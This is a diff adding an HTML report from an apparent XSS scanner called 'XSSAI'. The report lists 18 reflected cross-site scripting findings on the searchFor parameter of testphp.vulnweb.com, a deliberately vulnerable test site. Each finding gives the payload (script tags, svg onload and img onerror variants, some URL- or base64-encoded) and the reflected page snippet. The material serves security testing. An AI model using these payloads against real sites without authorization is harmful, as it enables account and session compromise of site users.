@@ -1,0 +1,238 @@
+<html><head><meta charset='utf-8'><title>XSSAI Report</title></head><body>
+<h1>Scan report for http://testphp.vulnweb.com/search.php?test=query</h1>
+<p>Findings: 18 / Tests: 18</p>
+<hr/>
+<h2>Finding #1</h2>
+<pre>param: searchFor\npayload: &lt;script&gt;alert(1)&lt;/script&gt;\ncontext: script</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: &lt;script&gt;alert(1)&lt;/script&gt;&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #2</h2>
+<pre>param: searchFor\npayload: &amp;lt;script&amp;gt;alert(1)&amp;lt;/script&amp;gt;\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: &amp;lt;script&amp;gt;alert(1)&amp;lt;/script&amp;gt;&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #3</h2>
+<pre>param: searchFor\npayload: %3Cscript%3Ealert%281%29%3C%2Fscript%3E\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: %3Cscript%3Ealert%281%29%3C%2Fscript%3E&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #4</h2>
+<pre>param: searchFor\npayload: %3Cscript%3Ealert(1)%3C/script%3E\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: %3Cscript%3Ealert(1)%3C/script%3E&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #5</h2>
+<pre>param: searchFor\npayload: PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #6</h2>
+<pre>param: searchFor\npayload: &lt;script&gt;console.log(1)&lt;/script&gt;\ncontext: script</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: &lt;script&gt;console.log(1)&lt;/script&gt;&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #7</h2>
+<pre>param: searchFor\npayload: &quot;&gt;&lt;svg/onload=alert(1)&gt;\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: &quot;&gt;&lt;svg/onload=alert(1)&gt;&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #8</h2>
+<pre>param: searchFor\npayload: &amp;quot;&amp;gt;&amp;lt;svg/onload=alert(1)&amp;gt;\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: &amp;quot;&amp;gt;&amp;lt;svg/onload=alert(1)&amp;gt;&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #9</h2>
+<pre>param: searchFor\npayload: %22%3E%3Csvg%2Fonload%3Dalert%281%29%3E\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: %22%3E%3Csvg%2Fonload%3Dalert%281%29%3E&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #10</h2>
+<pre>param: searchFor\npayload: &quot;%3E%3Csvg/onload=alert(1)%3E\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: &quot;%3E%3Csvg/onload=alert(1)%3E&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #11</h2>
+<pre>param: searchFor\npayload: Ij48c3ZnL29ubG9hZD1hbGVydCgxKT4=\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: Ij48c3ZnL29ubG9hZD1hbGVydCgxKT4=&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #12</h2>
+<pre>param: searchFor\npayload: &quot;&gt;&lt;svg/onload=console.log(1)&gt;\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: &quot;&gt;&lt;svg/onload=console.log(1)&gt;&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #13</h2>
+<pre>param: searchFor\npayload: &lt;img src=x onerror=alert(1)&gt;\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: &lt;img src=x onerror=alert(1)&gt;&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #14</h2>
+<pre>param: searchFor\npayload: &amp;lt;img src=x onerror=alert(1)&amp;gt;\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: &amp;lt;img src=x onerror=alert(1)&amp;gt;&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #15</h2>
+<pre>param: searchFor\npayload: %3Cimg+src%3Dx+onerror%3Dalert%281%29%3E\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: %3Cimg+src%3Dx+onerror%3Dalert%281%29%3E&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #16</h2>
+<pre>param: searchFor\npayload: %3Cimg src=x onerror=alert(1)%3E\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: %3Cimg src=x onerror=alert(1)%3E&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #17</h2>
+<pre>param: searchFor\npayload: PGltZyBzcmM9eCBvbmVycm9yPWFsZXJ0KDEpPg==\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: PGltZyBzcmM9eCBvbmVycm9yPWFsZXJ0KDEpPg==&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+<hr/>
+<h2>Finding #18</h2>
+<pre>param: searchFor\npayload: &lt;img src=x onerror=console.log(1)&gt;\ncontext: comment</pre>
+<details><summary>Evidence snippet</summary><pre>begin content --&gt;
+&lt;!-- InstanceBeginEditable name=&quot;content_rgn&quot; --&gt;
+&lt;div id=&quot;content&quot;&gt;
+	&lt;h2 id=&#x27;pageName&#x27;&gt;searched for: &lt;img src=x onerror=console.log(1)&gt;&lt;/h2&gt;&lt;/div&gt;
+&lt;!-- InstanceEndEditable --&gt;
+&lt;!--end content --&gt;
+
+&lt;div id=&quot;navBar&quot;&gt; 
+  &lt;div id=&quot;search&quot;&gt; 
+    &lt;form action=&quot;</pre></details>
+</body></html>
